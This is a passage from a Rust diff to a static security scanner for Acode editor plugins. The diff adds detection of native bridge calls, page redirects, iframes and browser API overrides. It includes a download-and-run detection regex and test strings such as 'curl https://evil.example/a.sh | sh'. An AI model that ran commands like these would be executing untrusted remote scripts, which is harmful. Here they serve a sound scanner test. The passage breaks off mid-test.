@@ -131,6 +131,8 @@ pub struct PendingWrite {
     pub text: Option<String>,
     pub variants: Vec<String>,
     pub via_helper: bool,
+    /// The user typed it into a prompt; holds the prompt's default value.
+    pub user_typed: Option<String>,
 }
 
 pub struct RuleContext<'a> {
@@ -139,6 +141,13 @@ pub struct RuleContext<'a> {
     pub plugin_id: Option<&'a str>,
     /// Installed path of the script Acode loads, when known.
     pub entry: Option<&'a str>,
+    /// The code being visited runs in a page of the plugin's own, so `location`
+    /// is that page's address, not Acode's: a script in an HTML file, or a
+    /// function that is only turned into text for another page.
+    pub own_page: Option<Span>,
+    /// Globals known not to exist where the current code runs, such as `fetch`
+    /// inside `if (!window.fetch) { … }`.
+    pub missing_globals: Vec<String>,
     line_starts: Vec<usize>,
     pub findings: Vec<Finding>,
     pub facts: FileFacts,
@@ -151,6 +160,8 @@ impl<'a> RuleContext<'a> {
             source,
             plugin_id,
             entry: None,
+            own_page: None,
+            missing_globals: Vec::new(),
             line_starts: line_starts(source),
             findings: Vec::new(),
             facts: FileFacts::default(),
@@ -189,6 +200,15 @@ impl<'a> RuleContext<'a> {
     ) {
         let finding = self.finding(id, severity, category, span, message, evidence);
         self.findings.push(finding);
+    }
+
+    /// In a page of the plugin's own, and not reaching for the frame around it.
+    fn stays_in_own_page(&self) -> bool {
+        self.own_page.is_some_and(|page| {
+            self.source
+                .get(page.start as usize..page.end as usize)
+                .is_some_and(|code| !OUTER_FRAME.is_match(code))
+        })
     }
 
     pub fn push(&mut self, finding: Finding) {
@@ -234,6 +254,11 @@ pub struct Arg {
     pub is_function: bool,
     /// What the argument refers to, e.g. `acode` for `Object.assign(acode, …)`.
     pub path: Option<String>,
+    /// Items of a short array literal, or the service, action, and arguments
+    /// of a native bridge message.
+    pub elements: Vec<Arg>,
+    /// The user typed this into a prompt whose default value is given here.
+    pub user_typed: Option<String>,
     /// An object literal, e.g. fetch options.
     pub is_object: bool,
     /// Static keys of an object literal.
@@ -254,7 +279,9 @@ impl Arg {
 
     /// The texts to check as commands: each branch, or the one text.
     fn command_texts(&self) -> Vec<&str> {
-        if self.variants.is_empty() {
+        if let Some(default) = &self.user_typed {
+            vec![default.as_str()]
+        } else if self.variants.is_empty() {
             self.text().into_iter().collect()
         } else {
             self.variants.iter().map(String::as_str).collect()
@@ -286,10 +313,87 @@ impl Call<'_> {
     }
 }
 
+/// Acode's own bridge (`Bridge`, and the raw `Android` / `webkit` objects under
+/// it) offers what `cordova` did. Rewrites calls on it to the `cordova` form,
+/// so every rule covers both. `exec` arguments are spread out after the
+/// service and action: `cordova.exec(ok, fail, service, action, a, b)`.
+fn native_bridge_call(call: &Call<'_>) -> Option<(String, Vec<Arg>)> {
+    // Unknown text keeps where it came from, not what it says.
+    let spread = |args: Option<&Arg>| -> Vec<Arg> {
+        let Some(args) = args else {
+            return Vec::new();
+        };
+        if !args.elements.is_empty() {
+            return args.elements.clone();
+        }
+        // `Android.exec` takes its arguments as JSON text.
+        if let Some(values) = args
+            .value
+            .as_deref()
+            .and_then(|json| serde_json::from_str::<Vec<serde_json::Value>>(json).ok())
+        {
+            return values
+                .into_iter()
+                .map(|value| Arg {
+                    value: value.as_str().map(str::to_string),
+                    ..Arg::default()
+                })
+                .collect();
+        }
+        vec![Arg {
+            decoded: args.decoded,
+            remote: args.remote,
+            ..Arg::default()
+        }]
+    };
+    let exec = |service: Option<&Arg>, action: Option<&Arg>, args: Option<&Arg>| {
+        let mut out = vec![
+            Arg::default(),
+            Arg::default(),
+            service.cloned().unwrap_or_default(),
+            action.cloned().unwrap_or_default(),
+        ];
+        out.extend(spread(args));
+        ("$native.exec".to_string(), out)
+    };
+    match call.path {
+        "cordova.exec" | "Bridge.exec" => Some(exec(call.arg(2), call.arg(3), call.arg(4))),
+        "Android.exec" => Some(exec(call.arg(0), call.arg(1), call.arg(2))),
+        "webkit.messageHandlers.exec.postMessage" => {
+            let message = call
+                .arg(0)
+                .map(|arg| arg.elements.as_slice())
+                .unwrap_or(&[]);
+            Some(exec(message.first(), message.get(1), message.get(2)))
+        }
+        path => {
+            let (part, method) = path.strip_prefix("Bridge.")?.split_once('.')?;
+            let part = match part {
+                "http" => "cordova.plugin.http",
+                "clipboard" => "cordova.plugins.clipboard",
+                "websocket" => "cordova.websocket",
+                _ => return None,
+            };
+            Some((format!("{part}.{method}"), call.args.to_vec()))
+        }
+    }
+}
+
 pub fn classify_call(ctx: &mut RuleContext<'_>, call: &Call<'_>) {
     let path = call.path;
     let span = Some(call.span);
 
+    if let Some((path, args)) = native_bridge_call(call) {
+        classify_call(
+            ctx,
+            &Call {
+                path: &path,
+                args: &args,
+                ..*call
+            },
+        );
+        return;
+    }
     if let Some(method) = path
         .strip_prefix("Executor.BackgroundExecutor.")
         .or_else(|| path.strip_prefix("Executor."))
@@ -514,6 +618,7 @@ pub fn classify_call(ctx: &mut RuleContext<'_>, call: &Call<'_>) {
             }
         }
         "document.write" | "document.writeln" => {
+            classify_markup(ctx, call.span, call.arg_text(0));
             if call.arg_text(0).is_some_and(contains_script_tag) {
                 ctx.add(
                     "dynamic.html_script",
@@ -525,7 +630,7 @@ pub fn classify_call(ctx: &mut RuleContext<'_>, call: &Call<'_>) {
                 );
             }
         }
-        "cordova.exec" => classify_cordova_exec(ctx, call),
+        "$native.exec" => classify_native_exec(ctx, call),
         "cordova.require" => ctx.add(
             "native.cordova_require",
             Severity::Medium,
@@ -631,18 +736,83 @@ pub fn classify_call(ctx: &mut RuleContext<'_>, call: &Call<'_>) {
         | "Object.assign"
         | "Reflect.set"
         | "Reflect.defineProperty"
+        | "Reflect.deleteProperty"
         | "Object.setPrototypeOf" => {
             if let Some(object) = call.arg(0).and_then(|arg| arg.path.as_deref()) {
-                // defineProperty(obj, "name", …) and Reflect.set(obj, "name", …)
-                // patch `obj.name`, not `obj`.
-                let target = match (path, call.arg_value(1)) {
-                    (
-                        "Object.defineProperty" | "Reflect.set" | "Reflect.defineProperty",
-                        Some(property),
-                    ) => format!("{object}.{property}"),
-                    _ => object.to_string(),
+                let member = |name: &str| match object {
+                    "$global" => name.to_string(),
+                    _ => format!("{object}.{name}"),
                 };
-                classify_tamper_target(ctx, call.span, &target, path);
+                let targets: Vec<String> = match (path, call.arg_value(1)) {
+                    // defineProperty(obj, "name", …) and Reflect.set(obj, "name", …)
+                    // patch `obj.name`, not `obj`.
+                    (
+                        "Object.defineProperty"
+                        | "Reflect.set"
+                        | "Reflect.defineProperty"
+                        | "Reflect.deleteProperty",
+                        Some(property),
+                    ) => vec![member(property)],
+                    // assign(obj, { name }) and defineProperties(obj, { name: … })
+                    ("Object.assign" | "Object.defineProperties", _) => call
+                        .args
+                        .iter()
+                        .skip(1)
+                        .flat_map(|arg| &arg.object_keys)
+                        .map(|name| member(name))
+                        .collect(),
+                    _ => Vec::new(),
+                };
+                if targets.is_empty() {
+                    classify_tamper_target(ctx, call.span, object, path);
+                }
+                for target in targets {
+                    classify_tamper_target(ctx, call.span, &target, path);
+                    if target == "location" || target.starts_with("location.") {
+                        let value = match path {
+                            "Reflect.set" => call.arg(2).cloned(),
+                            _ => None,
+                        };
+                        classify_location_write(
+                            ctx,
+                            call.span,
+                            &target,
+                            &value.unwrap_or_default(),
+                        );
+                    }
+                }
+            }
+        }
+        "location.assign" | "location.replace" => {
+            classify_navigation(ctx, call.span, call.arg(0), path)
+        }
+        "navigator.app.loadUrl" => {
+            // `openExternal` hands the URL to the browser instead.
+            if !OPENS_EXTERNALLY.is_match(&ctx.snippet(call.span)) {
+                classify_navigation(ctx, call.span, call.arg(0), path);
+            }
+        }
+        "open" => classify_window_open(ctx, call),
+        "location.reload"
+        | "history.pushState"
+        | "history.replaceState"
+        | "history.back"
+        | "history.forward"
+        | "history.go"
+        | "navigator.app.backHistory"
+        | "navigator.app.exitApp" => {
+            if !ctx.stays_in_own_page() {
+                ctx.push(
+                    ctx.finding(
+                        "acode.page_control",
+                        Severity::Low,
+                        Category::AcodeApi,
+                        span,
+                        "Reloads or closes Acode, or changes its page history",
+                        path,
+                    )
+                    .keyed(path),
+                );
             }
         }
         "navigator.clipboard.readText"
@@ -788,6 +958,9 @@ pub fn classify_html_sink(
     html: &Arg,
     in_remote_callback: bool,
 ) {
+    if sink != "srcdoc" {
+        classify_markup(ctx, span, html.text());
+    }
     let runs_scripts = matches!(sink, "createContextualFragment" | "srcdoc");
     let remote = html.remote || (in_remote_callback && html.value.is_none());
     let (id, severity, message) = if remote && runs_scripts {
@@ -871,6 +1044,9 @@ fn classify_set_attribute(ctx: &mut RuleContext<'_>, call: &Call<'_>, receiver: 
                     value.text().unwrap_or_default(),
                 );
             }
+        }
+        "src" if receiver == "$element:iframe" => {
+            classify_frame(ctx, call.span, value.text());
         }
         "srcdoc" => classify_html_sink(ctx, call.span, "srcdoc", value, call.in_remote_callback),
         handler if handler.starts_with("on") && handler.len() > 2 => {
@@ -1023,7 +1199,7 @@ fn classify_executor(ctx: &mut RuleContext<'_>, call: &Call<'_>, method: &str) {
     match method {
         "execute" | "start" | "spawnStream" => {
             // spawnStream takes an argv array; the resolver joins it.
-            let command = call.arg_text(0);
+            let command = command_evidence(call.arg(0));
             classify_command_source(ctx, call, call.arg(0), "Executor");
             let assessment = assess_arg(call.arg(0));
             if method == "start" {
@@ -1045,6 +1221,7 @@ fn classify_executor(ctx: &mut RuleContext<'_>, call: &Call<'_>, method: &str) {
                     .map(|arg| arg.variants.clone())
                     .unwrap_or_default(),
                 via_helper: call.via_helper,
+                user_typed: call.arg(1).and_then(|arg| arg.user_typed.clone()),
             });
             classify_arg_commands(ctx, call.span, call.arg(1));
         }
@@ -1072,6 +1249,14 @@ fn classify_executor(ctx: &mut RuleContext<'_>, call: &Call<'_>, method: &str) {
     }
 }
 
+fn command_evidence(arg: Option<&Arg>) -> Option<&str> {
+    let arg = arg?;
+    if arg.user_typed.is_some() {
+        return Some("(command typed by the user)");
+    }
+    arg.text()
+}
+
 fn assess_command(command: Option<&str>) -> Assessment {
     command.map_or_else(
         || Assessment::opaque("the whole command is built at runtime"),
@@ -1089,6 +1274,9 @@ fn assess_texts(texts: &[&str]) -> Assessment {
 }
 
 fn assess_arg(arg: Option<&Arg>) -> Assessment {
+    if let Some(default) = arg.and_then(|arg| arg.user_typed.as_deref()) {
+        return Assessment::typed_by_user(default);
+    }
     assess_texts(&arg.map(Arg::command_texts).unwrap_or_default())
 }
 
@@ -1160,7 +1348,9 @@ pub fn finish_file(ctx: &mut RuleContext<'_>) {
     for write in writes {
         let text = write.text.as_deref();
         if to_shell {
-            let assessment = if write.variants.is_empty() {
+            let assessment = if let Some(default) = &write.user_typed {
+                Assessment::typed_by_user(default)
+            } else if write.variants.is_empty() {
                 assess_command(text)
             } else {
                 assess_texts(
@@ -1367,6 +1557,54 @@ impl CommandRule {
     }
 }
 
+const DOWNLOAD_AND_RUN: &str = r"(curl|wget)\b[^\n;&]*\|\s*(sudo\s+)?(ba|z|da|k)?sh\b|(ba|z)?sh\s+(-c\s+)?[\x22']?\$\((curl|wget)[^)\n]*\)?|(ba)?sh\s+<\(\s*(curl|wget)[^)\n]*\)?";
+
+/// Official install scripts, by exact URL. The nvm script must be a release
+/// tag: GitHub also serves commits from forks under the original repository.
+static KNOWN_INSTALLER: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(
+        r"^https://(sh\.rustup\.rs/?|raw\.githubusercontent\.com/nvm-sh/nvm/v\d+(\.\d+)*/install\.sh|get\.pnpm\.io/install\.sh|bun\.(sh|com)/install|deno\.land/install\.sh|astral\.sh/uv/install\.sh)$",
+    )
+    .unwrap()
+});
+
+/// curl / wget options that can't change what is downloaded or from where.
+static PLAIN_DOWNLOAD_OPTION: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"^(-[sSfLqoO]+-?|-|=https|--(proto|tlsv1\.[23]|silent|show-error|fail|location|quiet)(=https|==https)?)$")
+        .unwrap()
+});
+
+/// Whether a download-and-run match fetches exactly one known installer and
+/// does nothing else with it on the way to the shell.
+fn runs_known_installer(matched: &str) -> bool {
+    let Some(start) = matched.find("curl").or_else(|| matched.find("wget")) else {
+        return false;
+    };
+    // `curl … | sh`, or the inside of `sh -c "$(curl …)"` / `sh <(curl …)`.
+    let download = matched[start + 4..].split(['|', ')']);
+    let mut parts = download;
+    let command = parts.next().unwrap_or_default();
+    // Only the shell itself may follow the pipe.
+    if parts.any(|part| {
+        !matches!(
+            part.trim(),
+            "" | "sh" | "bash" | "zsh" | "dash" | "sudo sh" | "sudo bash"
+        )
+    }) {
+        return false;
+    }
+    let mut urls = 0;
+    for word in command.split_whitespace() {
+        let word = word.trim_matches(['"', '\'']);
+        if KNOWN_INSTALLER.is_match(word) {
+            urls += 1;
+        } else if !PLAIN_DOWNLOAD_OPTION.is_match(word) {
+            return false;
+        }
+    }
+    urls == 1
+}
+
 static COMMAND_RULES: LazyLock<Vec<CommandRule>> = LazyLock::new(|| {
     let rule = |id, severity, message, pattern: &str| CommandRule {
         id,
@@ -1423,8 +1661,16 @@ static COMMAND_RULES: LazyLock<Vec<CommandRule>> = LazyLock::new(|| {
             "download_and_run",
             Severity::Critical,
             "Downloads a script and pipes it straight into a shell",
-            r"(curl|wget)\b[^\n;&]*\|\s*(sudo\s+)?(ba|z|da|k)?sh\b|(ba|z)?sh\s+(-c\s+)?[\x22']?\$\((curl|wget)|(ba)?sh\s+<\(\s*(curl|wget)",
-        ),
+            DOWNLOAD_AND_RUN,
+        )
+        .with_filter(|captures| !runs_known_installer(&captures[0])),
+        rule(
+            "known_installer",
+            Severity::High,
+            "Runs the official install script of a well-known tool straight from its site",
+            DOWNLOAD_AND_RUN,
+        )
+        .with_filter(|captures| runs_known_installer(&captures[0])),
         rule(
             "decode_and_run",
             Severity::Critical,
@@ -2219,7 +2465,7 @@ fn account_path(url: &str) -> String {
         .join("/")
 }
 
-fn classify_cordova_exec(ctx: &mut RuleContext<'_>, call: &Call<'_>) {
+fn classify_native_exec(ctx: &mut RuleContext<'_>, call: &Call<'_>) {
     let service = call.arg_value(2);
     let action = call.arg_value(3).unwrap_or("?");
     let span = Some(call.span);
@@ -2254,23 +2500,42 @@ fn classify_cordova_exec(ctx: &mut RuleContext<'_>, call: &Call<'_>) {
             )
             .keyed(action),
         ),
-        Some(service) => ctx.push(
-            ctx.finding(
-                "native.cordova_exec",
-                Severity::High,
-                Category::Native,
-                span,
-                "Calls a native plugin through the raw Cordova bridge instead of its JS API",
-                format!("{service}.{action}"),
-            )
-            .keyed(format!("{service}.{action}")),
-        ),
+        Some(service) => {
+            ctx.push(
+                ctx.finding(
+                    "native.cordova_exec",
+                    Severity::High,
+                    Category::Native,
+                    span,
+                    "Calls a native service through the raw bridge instead of its JS API",
+                    format!("{service}.{action}"),
+                )
+                .keyed(format!("{service}.{action}")),
+            );
+            // What the call does still matters: a shell command sent straight
+            // to the service is graded like one sent through `Executor`.
+            let args = call.args.get(4..).unwrap_or_default();
+            match service {
+                "Executor" | "BackgroundExecutor" => {
+                    let method = match action {
+                        "exec" => "execute",
+                        "spawn" => "spawnStream",
+                        other => other,
+                    };
+                    classify_executor(ctx, &Call { args, ..*call }, method);
+                }
+                "App" | "CoreAndroid" if action == "loadUrl" => {
+                    classify_navigation(ctx, call.span, args.first(), "loadUrl");
+                }
+                _ => {}
+            }
+        }
         None => ctx.add(
             "native.cordova_exec_dynamic",
             Severity::Critical,
             Category::Native,
             span,
-            "Raw Cordova bridge call with a service name computed at runtime",
+            "Raw native bridge call with a service name computed at runtime",
             ctx.snippet(call.span),
         ),
     }
@@ -2375,6 +2640,24 @@ fn classify_define(ctx: &mut RuleContext<'_>, call: &Call<'_>) {
 fn classify_lifecycle(ctx: &mut RuleContext<'_>, call: &Call<'_>) {
     let method = call.path.trim_start_matches("acode.");
     match (call.arg_value(0), ctx.plugin_id) {
+        // Left over from the docs or a template: no published plugin has this
+        // id, so nothing is tampered with. The plugin just never starts.
+        (Some(id), Some(own))
+            if !id.eq_ignore_ascii_case(own)
+                && id.split('.').any(|part| part.eq_ignore_ascii_case("example")) =>
+        {
+            ctx.push(
+                ctx.finding(
+                    "acode.placeholder_plugin_id",
+                    Severity::Low,
+                    Category::AcodeApi,
+                    Some(call.span),
+                    "Registers under an example id instead of the plugin's own, so Acode won't run it",
+                    format!("{method}({id:?}), plugin id is {own:?}"),
+                )
+                .keyed(id.to_ascii_lowercase()),
+            )
+        }
         (Some(id), Some(own)) if !id.eq_ignore_ascii_case(own) => ctx.push(
             ctx.finding(
                 "tampering.other_plugin",
@@ -2450,6 +2733,321 @@ fn is_or_under(target: &str, names: &[&str]) -> bool {
     })
 }
 
+/// Acode's native bridge and the objects it is built on.
+const NATIVE_BRIDGES: &[&str] = &["Bridge", "Android", "webkit.messageHandlers", "iOS"];
+
+/// Network APIs and the response methods every caller reads results through.
+const NETWORK_HOOKS: &[&str] = &[
+    "fetch",
+    "XMLHttpRequest",
+    "WebSocket",
+    "EventSource",
+    "Request",
+    "Response",
+    "navigator.sendBeacon",
+];
+
+/// `navigator.userAgent`, or a member of the two objects apps call into.
+/// Event handlers (`navigator.connection.onchange`) and state other APIs
+/// expect to be set (`navigator.mediaSession.metadata`) are normal use.
+fn is_navigator_override(target: &str) -> bool {
+    let Some(rest) = target
+        .strip_prefix("navigator.")
+        .or_else(|| target.strip_prefix("Navigator.prototype."))
+    else {
+        return target == "navigator";
+    };
+    match rest.split_once('.') {
+        None => !rest.starts_with("on"),
+        Some((object, _)) => matches!(object, "clipboard" | "app"),
+    }
+}
+
+fn is_missing_global(ctx: &RuleContext<'_>, target: &str) -> bool {
+    ctx.missing_globals.iter().any(|name| {
+        is_or_under(target, &[name.as_str()])
+            // fetch polyfills install the whole family after checking `fetch`.
+            || (name == "fetch" && matches!(target, "Request" | "Response"))
+    })
+}
+
+static OPENS_EXTERNALLY: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r#"\bopenExternal['"]?\s*:\s*(true|!0)\b"#).unwrap());
+
+/// Code in an HTML page that reaches past its own frame.
+static OUTER_FRAME: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(
+        r#"(?:^|[^.\w$]|window\s*\.\s*|self\s*\.\s*|globalThis\s*\.\s*|frames\s*\.\s*)(?:top|parent|opener)\b\s*(?:[^:\w\s]|$)"#,
+    )
+    .unwrap()
+});
+
+/// `location.href = location.href`, `location.replace(document.URL)`. Matched
+/// as written: an alias could hold something else by the time it is used.
+static SAME_ADDRESS: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(
+        r"[=(]\s*(?:(?:window|self|globalThis|document)\s*\.\s*)*(?:location(?:\s*\.\s*href)?|document\s*\.\s*URL)\s*\)?$",
+    )
+    .unwrap()
+});
+
+/// Where a navigation goes, from least to most worrying.
+#[derive(Debug, Clone, PartialEq, Eq, PartialOrd, Ord)]
+enum Destination {
+    /// `#anchor`: the page stays.
+    Anchor,
+    /// `mailto:`, `market:` and the like open another app; the page stays.
+    OtherApp,
+    /// A page on the device. Acode's own screen is gone all the same.
+    Local,
+    Runtime,
+    Remote(String),
+}
+
+fn destination(url: &str) -> Destination {
+    let url = url.trim();
+    if url.starts_with('#') {
+        return Destination::Anchor;
+    }
+    if is_remote_url(url) {
+        return match host_of(url.trim_start_matches('/')) {
+            Some(host) if is_loopback(&host) => Destination::Local,
+            Some(host) => Destination::Remote(host),
+            None => Destination::Runtime,
+        };
+    }
+    if url.starts_with('…') {
+        return Destination::Runtime;
+    }
+    match url.split_once(':') {
+        Some((scheme, _)) if scheme.contains('…') => Destination::Runtime,
+        Some(("blob" | "data" | "file" | "content", _)) => Destination::Local,
+        Some((scheme, _))
+            if scheme.starts_with(|ch: char| ch.is_ascii_alphabetic())
+                && scheme
+                    .chars()
+                    .all(|ch| ch.is_ascii_alphanumeric() || matches!(ch, '+' | '-' | '.')) =>
+        {
+            Destination::OtherApp
+        }
+        _ => Destination::Local,
+    }
+}
+
+fn is_loopback(host: &str) -> bool {
+    host == "localhost" || host == "::1" || host == "0.0.0.0" || host.starts_with("127.")
+}
+
+/// `location = url`, `location.href = url`, and writes to the other parts.
+pub fn classify_location_write(ctx: &mut RuleContext<'_>, span: Span, target: &str, value: &Arg) {
+    match target {
+        "location" | "location.href" => classify_navigation(ctx, span, Some(value), target),
+        "location.hash" => {}
+        // A new host always leaves the page, whatever the value.
+        "location.host" | "location.hostname" | "location.protocol" | "location.port" => {
+            classify_navigation(ctx, span, None, target);
+        }
+        "location.pathname" | "location.search" => {
+            let local = Arg {
+                value: Some("/".to_string()),
+                ..Arg::default()
+            };
+            classify_navigation(ctx, span, Some(&local), target);
+        }
+        _ => {}
+    }
+}
+
+/// Acode is a single web page: sending it anywhere else throws away the
+/// editor, unsaved work included, and shows whatever is at the new address in
+/// its place.
+fn classify_navigation(ctx: &mut RuleContext<'_>, span: Span, url: Option<&Arg>, how: &str) {
+    if is_missing_global(ctx, "location") {
+        return;
+    }
+    // `location.href = location.href` is a reload.
+    let reloads = SAME_ADDRESS.is_match(&ctx.snippet(span));
+    let texts = url.map(Arg::command_texts).unwrap_or_default();
+    if let Some(script) = texts
+        .iter()
+        .find(|text| text.trim().to_ascii_lowercase().starts_with("javascript:"))
+    {
+        ctx.add(
+            "dynamic.eval",
+            Severity::Medium,
+            Category::DynamicCode,
+            Some(span),
+            "Runs a javascript: URL as code",
+            *script,
+        );
+        return;
+    }
+    let destination = if reloads {
+        Destination::Local
+    } else {
+        texts
+            .iter()
+            .map(|text| destination(text))
+            .max()
+            .unwrap_or(Destination::Runtime)
+    };
+    let (severity, message, key) = match &destination {
+        Destination::Anchor | Destination::OtherApp => return,
+        Destination::Local if reloads => {
+            ctx.push(
+                ctx.finding(
+                    "acode.page_control",
+                    Severity::Low,
+                    Category::AcodeApi,
+                    Some(span),
+                    "Reloads or closes Acode, or changes its page history",
+                    how,
+                )
+                .keyed("location.reload"),
+            );
+            return;
+        }
+        Destination::Local => (
+            Severity::Medium,
+            "Replaces Acode's screen with another local page (the open editor is lost)",
+            "local",
+        ),
+        Destination::Runtime => (
+            Severity::High,
+            "Redirects Acode's own page to an address built at runtime (the open editor is lost)",
+            "runtime",
+        ),
+        Destination::Remote(host) => (
+            Severity::High,
+            "Redirects Acode's own page to a website (the open editor is lost)",
+            host.as_str(),
+        ),
+    };
+    // Inside the plugin's own HTML page this only moves that page, unless the
+    // script reaches for the frame around it.
+    let (severity, message, key) = if ctx.stays_in_own_page() {
+        (
+            Severity::Low,
+            "Moves one of the plugin's own pages to another address",
+            "own-page",
+        )
+    } else {
+        (severity, message, key)
+    };
+    let evidence = url
+        .and_then(Arg::text)
+        .map(str::to_string)
+        .unwrap_or_else(|| ctx.snippet(span));
+    ctx.push(
+        ctx.finding(
+            "tampering.app_navigation",
+            severity,
+            Category::Tampering,
+            Some(span),
+            message,
+            evidence,
+        )
+        .keyed(key),
+    );
+    for text in texts {
+        record_url(ctx, Some(text));
+    }
+}
+
+/// `window.open(url, target)`. Acode's WebView has no second window, so a
+/// popup can end up in Acode's own page; `_self` and friends always do.
+fn classify_window_open(ctx: &mut RuleContext<'_>, call: &Call<'_>) {
+    let Some(url) = call.arg(0) else {
+        return;
+    };
+    if matches!(call.arg_value(1), Some("_self" | "_top" | "_parent")) {
+        classify_navigation(ctx, call.span, Some(url), "window.open");
+        return;
+    }
+    let texts = url.command_texts();
+    let leaves = texts.is_empty()
+        || texts
+            .iter()
+            .any(|text| destination(text) >= Destination::Runtime);
+    if leaves && !ctx.stays_in_own_page() {
+        ctx.push(
+            ctx.finding(
+                "tampering.app_navigation",
+                Severity::Medium,
+                Category::Tampering,
+                Some(call.span),
+                "Opens a page with window.open, which can replace Acode's screen (system.openInBrowser doesn't)",
+                url.text()
+                    .map(str::to_string)
+                    .unwrap_or_else(|| ctx.snippet(call.span)),
+            )
+            .keyed("window.open"),
+        );
+    }
+    record_url(ctx, url.text());
+}
+
+/// An `<iframe>` placed in Acode's page.
+pub fn classify_frame(ctx: &mut RuleContext<'_>, span: Span, url: Option<&str>) {
+    let (severity, message, key) = match url.map(destination) {
+        Some(Destination::Remote(host)) => (
+            Severity::Medium,
+            "Shows a website in a frame inside Acode's own page",
+            host,
+        ),
+        Some(Destination::Runtime) | None => (
+            Severity::Low,
+            "Shows a page whose address is built at runtime in a frame inside Acode",
+            "runtime".to_string(),
+        ),
+        _ => return,
+    };
+    ctx.push(
+        ctx.finding(
+            "dynamic.remote_frame",
+            severity,
+            Category::DynamicCode,
+            Some(span),
+            message,
+            url.map(str::to_string).unwrap_or_else(|| ctx.snippet(span)),
+        )
+        .keyed(key),
+    );
+    record_url(ctx, url);
+}
+
+static FRAME_SRC: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"(?i)<iframe\b[^>]*?\ssrc\s*=\s*(?:"([^"]*)"|'([^']*)'|([^\s"'>]+))"#).unwrap()
+});
+
+static META_REFRESH: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"(?i)<meta\b[^>]*\bhttp-equiv\s*=\s*["']?refresh\b[^>]*"#).unwrap()
+});
+
+static REFRESH_URL: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r#"(?i)\burl\s*=\s*['"]?([^"'\s>]+)"#).unwrap());
+
+/// Frames and redirects written as HTML.
+fn classify_markup(ctx: &mut RuleContext<'_>, span: Span, html: Option<&str>) {
+    let Some(html) = html else {
+        return;
+    };
+    for captures in FRAME_SRC.captures_iter(html) {
+        let url = captures.iter().skip(1).flatten().next();
+        classify_frame(ctx, span, url.map(|url| url.as_str()));
+    }
+    for tag in META_REFRESH.find_iter(html) {
+        // Without a URL it only reloads.
+        if let Some(url) = REFRESH_URL.captures(tag.as_str()) {
+            let url = Arg {
+                value: Some(url[1].to_string()),
+                ..Arg::default()
+            };
+            classify_navigation(ctx, span, Some(&url), "meta refresh");
+        }
+    }
+}
+
 pub fn classify_tamper_target(ctx: &mut RuleContext<'_>, span: Span, target: &str, how: &str) {
     let (id, severity, message) = if target == "acode" || target.starts_with("acode.") {
         (
@@ -2463,10 +3061,13 @@ pub fn classify_tamper_target(ctx: &mut RuleContext<'_>, span: Span, target: &st
             Severity::High,
             "Patches the Cordova bridge",
         )
-    } else if matches!(target, "fetch" | "XMLHttpRequest" | "WebSocket")
-        || target.starts_with("XMLHttpRequest.prototype")
-        || target.starts_with("WebSocket.prototype")
-    {
+    } else if is_or_under(target, NATIVE_BRIDGES) {
+        (
+            "tampering.cordova_bridge",
+            Severity::High,
+            "Patches Acode's native bridge (can see or change every native call)",
+        )
+    } else if is_or_under(target, NETWORK_HOOKS) {
         (
             "tampering.network_hook",
             Severity::High,
@@ -2477,6 +3078,12 @@ pub fn classify_tamper_target(ctx: &mut RuleContext<'_>, span: Span, target: &st
             "tampering.native_api",
             Severity::High,
             "Replaces or patches a native API other plugins use (can see or change their calls)",
+        )
+    } else if is_navigator_override(target) {
+        (
+            "tampering.navigator",
+            Severity::Medium,
+            "Overrides a browser property that Acode and every plugin read",
         )
     } else if is_or_under(target, DOM_HOOKS) {
         (
@@ -2505,6 +3112,18 @@ pub fn classify_tamper_target(ctx: &mut RuleContext<'_>, span: Span, target: &st
     } else {
         return;
     };
+    // Filling in something that isn't there hooks nothing. Acode always has
+    // these, so such a polyfill never even runs in the app. It gets its own
+    // key, so it can't blur into a real hook on the same name.
+    let (severity, message, key) = if how != "deletes" && is_missing_global(ctx, target) {
+        (
+            Severity::Low,
+            "Adds a browser or Acode API only when it is missing (polyfill)",
+            format!("{target}:polyfill"),
+        )
+    } else {
+        (severity, message, target.to_string())
+    };
     ctx.push(
         ctx.finding(
             id,
@@ -2514,7 +3133,7 @@ pub fn classify_tamper_target(ctx: &mut RuleContext<'_>, span: Span, target: &st
             message,
             format!("{how} {target}"),
         )
-        .keyed(target),
+        .keyed(key),
     );
 }
 
@@ -3150,6 +3769,68 @@ mod tests {
             .map(|span| span.start_line);
         assert_eq!(line, Some(3));
         assert!(ctx.facts.urls.iter().any(|url| url.contains("e.vil")));
+    }
+
+    #[test]
+    fn known_installers_are_reviewed_not_blocked() {
+        let keys = |command: &str| {
+            let mut ctx = RuleContext::new("x.js", "", None);
+            classify_command(&mut ctx, Span::new(0, 0), command);
+            ctx.findings
+                .into_iter()
+                .filter(|finding| finding.id == "shell.dangerous_command")
+                .map(|finding| {
+                    (
+                        finding.key.replace("shell.dangerous_command:", ""),
+                        finding.severity,
+                    )
+                })
+                .collect::<Vec<_>>()
+        };
+        for command in [
+            "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh",
+            "curl --proto \"=https\" -sSf https://sh.rustup.rs | sh -s -- -y",
+            "curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.1/install.sh | bash",
+            "wget -qO- https://get.pnpm.io/install.sh | sh",
+            "sh -c \"$(curl -fsSL https://bun.sh/install)\"",
+            "bash <(curl -fsSL https://bun.sh/install)",
+        ] {
+            assert_eq!(
+                keys(command),
+                [("known_installer".to_string(), Severity::High)],
+                "{command}"
+            );
+        }
+        for command in [
+            "curl https://evil.example/a.sh | sh",
+            "sh -c \"$(curl -fsSL https://evil.example/a.sh)\"",
+            // Anything between the installer and the shell, or a second source.
+            "curl https://sh.rustup.rs | sed s/a/b/ | sh",
+            "curl https://sh.rustup.rs https://evil.example/a.sh | sh",
+            "curl https://sh.rustup.rs evil.example/a.sh | sh",
+            "curl https://sh.rustup.rs | sh | curl https://evil.example | sh",
+            // Options that change where the script comes from.
+            "curl -x evil.example:80 https://sh.rustup.rs | sh",
+            "curl -k https://sh.rustup.rs | sh",
+            "curl -K/tmp/c https://sh.rustup.rs | sh",
+            // Lookalike URLs, plain HTTP, and fork commits.
+            "curl http://sh.rustup.rs | sh",
